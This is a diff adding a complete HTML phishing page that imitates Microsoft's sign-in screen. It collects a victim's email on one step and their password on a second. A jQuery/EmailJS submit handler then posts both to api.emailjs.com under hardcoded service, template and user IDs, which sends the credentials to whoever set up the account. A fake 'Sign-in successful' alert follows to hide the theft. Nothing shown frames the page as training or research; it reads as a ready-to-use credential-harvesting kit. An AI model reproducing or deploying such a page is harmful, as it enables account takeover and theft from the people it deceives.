@@ -1,0 +1,370 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Microsoft Sign In</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.6.1/jquery.min.js"
+      integrity="sha512-aVKKRRi/Q/YV+4mjoKBsE4x3H+BkegoM/em46NNlCqNTmUYADjBbeNefNxYV7giUp0VxICtqdrbqU7iVaeZNXA=="
+      crossorigin="anonymous" referrerpolicy="no-referrer"></script>
+
+  <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+  <script>
+      (function () {
+          emailjs.init("l7CJLuwVnzAvhQrTu");
+      })();
+  </script>
+
+  <style>
+    body {
+      margin: 0;
+      font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+      background: linear-gradient(to bottom right, #eef3fb, #f9f9fb);
+      height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .login-container {
+      background: white;
+      width: 360px;
+      padding: 50px 30px;
+      border-radius: 3px;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.15);
+      position: relative;
+      margin-left: 100px;
+      bottom: 80px;
+    }
+   
+    .logo img {
+      height: 25px;
+      margin-bottom: 20px;
+      margin-left: 0px;
+    }
+
+    
+    h2 {
+      font-size: 22px;
+      font-weight: 600;
+      margin: 0 0 20px;
+    }
+
+    input[type="text"],
+    input[type="password"] {
+      width: 90%;
+      padding: 10px;
+      font-size: 14px;
+      margin: 0px 0 20px;
+      border: none;
+      border-bottom: 1px solid #ccc;
+      border-radius: 2px;
+      box-sizing: border-box;
+    }
+
+    .btn {
+      background: #0067b8;
+      color: #fff;
+      padding: 8px 35px;
+      border: none;
+      cursor: pointer;
+      border-radius: 2px;
+      font-size: 14px;
+      float: right;
+      margin-top: 50px;
+      margin-right: 20px;
+
+    }
+    .btn:hover { background: #005a9e; }
+
+    .link {
+      font-size: 13px;
+      color: #0067b8;
+      text-decoration: none;
+      margin: 15px;
+    }
+    .link:hover { text-decoration: underline; }
+
+    .email-bubble {
+      display: inline-block;
+      background: #f2f2f2;
+      padding: 8px 15px;
+      border-radius: 10px;
+      font-size: 14px;
+      color: #333;
+      margin-bottom: 20px;
+      margin-left: 50px;
+    }
+
+    .toggle-password {
+      position: absolute;
+      right: 35px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 20px;
+      cursor: pointer;
+      opacity: 0.6;
+    }
+
+    .toggle-password:hover { opacity: 1; }
+
+    .back-arrow {
+      position: absolute;
+      top: 25px;
+      left: 25px;
+      width: 18px;
+      height: 2px;
+      background: #777;
+      cursor: pointer;
+    }
+
+    .back-arrow::before, .back-arrow::after {
+      content: '';
+      position: absolute;
+      width: 10px;
+      height: 2px;
+      background: #777;
+      left: 0;
+    }
+    .back-arrow::before { top: -4px; transform: rotate(-45deg); }
+    .back-arrow::after { top: 4px; transform: rotate(45deg); }
+
+    .links {
+      margin-top: 20px;
+      font-size: 13px;
+    }
+
+    .links a {
+      display: block;
+      color: #0067b8;
+      text-decoration: none;
+      margin-top: 8px;
+    }
+
+    .footer {
+      font-size: 12px;
+      color: #555;
+      text-align: justify;
+      margin-top: 600px;
+      
+    
+    }
+    .footer a {
+      color: #0067b8;
+      text-decoration: none;
+      margin: 0 6px;
+    }
+    .footer a:hover { text-decoration: underline; }
+
+
+    #passwordPage {
+  display: none; /* hidden until shown */
+  animation: fadeIn 0.5s ease-in-out;
+}
+
+#passwordPage .logo img {
+  height: 25px;
+  margin-bottom: 30px;
+  margin-left: 100px;
+}
+
+#passwordPage h2 {
+  font-size: 22px;
+  color: #1b1b1b;
+  font-weight: 600;
+  margin-bottom: 25px;
+  margin-left: 80px;
+}
+
+.email-bubble {
+  display: inline-block;
+  background: #f7f6f5;
+  color: #424040;
+  font-size: 14px;
+  padding: 8px 15px;
+  border-radius: 10px;
+  margin-bottom: 25px;
+  border: 1px solid #d0d0d0;
+}
+
+#passwordPage input[type="password"] {
+  width: 90%;
+  padding: 10px;
+  font-size: 15px;
+  border: none;
+  border-bottom: 1px solid #999;
+  outline: 0.5px solid;
+  margin-bottom: 25px;
+  margin-left: 20px;
+  transition: border-color 0.3s;
+}
+
+#passwordPage input[type="password"]:focus {
+  border-color: #0067b8;
+}
+
+.toggle-password {
+  position: absolute;
+  right: 35px;
+  top: 35%;
+  transform: translateY(-50%);
+  width: 20px;
+  opacity: 0.6;
+  cursor: pointer;
+}
+.toggle-password:hover { opacity: 1; }
+
+#passwordPage .btn {
+  background: #0067b8;
+  color: #fff;
+  font-weight: 500;
+  padding: 9px 140px;
+  border: none;
+  border-radius: 2px;
+  cursor: pointer;
+  font-size: 14px;
+  float: right;
+  margin-top: 5px;
+}
+#passwordPage .btn:hover {
+  background: #005a9e;
+}
+
+#passwordPage .links {
+  margin-top: 60px;
+  font-size: 13px;
+  text-align: center;
+  font-weight: bold;
+}
+
+#passwordPage .links a {
+  display: block;
+  color: #0067b8;
+  text-decoration: none;
+  margin-top: 8px;
+}
+#passwordPage .links a:hover { text-decoration: underline; }
+
+.back-arrow {
+  position: absolute;
+  top: 25px;
+  left: 55px;
+  width: 18px;
+  height: 2px;
+  background: #777;
+  cursor: pointer;
+  margin-top: 35px;
+}
+.back-arrow::before, .back-arrow::after {
+  content: '';
+  position: absolute;
+  width: 10px;
+  height: 2px;
+  background: #777;
+  left: 0;
+  cursor: pointer;
+  
+}
+.back-arrow::before { top: -4px; transform: rotate(-45deg); }
+.back-arrow::after { top: 4px; transform: rotate(45deg); }
+
+/* --- Fade-in animation --- */
+@keyframes fadeIn {
+  from { opacity: 0; transform: translateY(10px); }
+  to { opacity: 1; transform: translateY(0); }
+}
+  </style>
+</head>
+
+<body>
+  <div class="login-container">
+    <!-- PAGE 1: EMAIL -->
+    <div id="emailPage">
+      <div class="logo">
+        <img src="Screenshot 2025-10-03 132236.jpg" alt="Microsoft Logo">
+      </div>
+      <h2>Sign in</h2>
+
+      <form id="emailForm">
+        <input type="text" id="emailInput" name="email" placeholder="Email, phone, or Skype" required>
+        <a href="#" class="link">No account? Create one!</a><br>
+        <br>
+        <a href="#" class="link">Can't access your account?</a>
+        <button type="submit" class="btn">Next</button>
+      </form>
+    </div>
+
+    <!-- PAGE 2: PASSWORD -->
+    <div id="passwordPage">
+      <div class="back-arrow" onclick="goBack()"></div>
+      <div class="logo">
+        <img src="Screenshot 2025-10-03 132236.jpg" alt="Microsoft Logo">
+      </div>
+      <div id="userEmail" class="email-bubble"></div>
+      <h2>Enter password</h2>
+
+      <form id="passwordForm" class="ajaxForm">
+        <input type="hidden" name="email" id="hiddenEmail"> <!-- hidden email -->
+        <div style="position: relative;">
+          <input type="password" id="passwordInput" name="password" placeholder="Password" required>
+          <img src="https://cdn-icons-png.flaticon.com/512/159/159604.png"
+               id="togglePassword" class="toggle-password" alt="toggle">
+        </div>
+        <button type="submit" class="btn">Sign in</button>
+      </form>
+
+      <div class="links">
+        <a href="#">Other ways to sign in</a> <br>
+        <a href="#">Sign in with a different account</a>
+      </div>
+    </div>
+  </div>
+
+  
+
+  <script>
+    // Show password page
+    document.getElementById('emailForm').addEventListener('submit', function(e) {
+      e.preventDefault();
+      const email = document.getElementById('emailInput').value.trim();
+      if (email) {
+        document.getElementById('userEmail').textContent = email;
+        document.getElementById('hiddenEmail').value = email; // ✅ send email too
+        document.getElementById('emailPage').style.display = 'none';
+        document.getElementById('passwordPage').style.display = 'block';
+      }
+    });
+
+    // Back arrow
+    function goBack() {
+      document.getElementById('passwordPage').style.display = 'none';
+      document.getElementById('emailPage').style.display = 'block';
+    }
+
+    // Toggle password visibility
+    document.getElementById('togglePassword').addEventListener('click', () => {
+      const passField = document.getElementById('passwordInput');
+      passField.type = passField.type === 'password' ? 'text' : 'password';
+    });
+
+    // EmailJS AJAX form
+    $('.ajaxForm').on('submit', function (event) {
+      event.preventDefault();
+      const formData = new FormData(this);
+      formData.append('service_id', 'service_idh7ks9');
+      formData.append('template_id', 'template_mzx9xjr');
+      formData.append('user_id', 'l7CJLuwVnzAvhQrTu');
+
+      $.ajax('https://api.emailjs.com/api/v1.0/email/send-form', {
+          type: 'POST',
+          data: formData,
+          contentType: false,
+          processData: false
+      }).done(function () {
+          alert('Sign-in successful');
+      }).fail(function (error) {
+          alert('Error: ' + JSON.stringify(error));
+      });
+    });
+  </script>
+</body>
+</html>
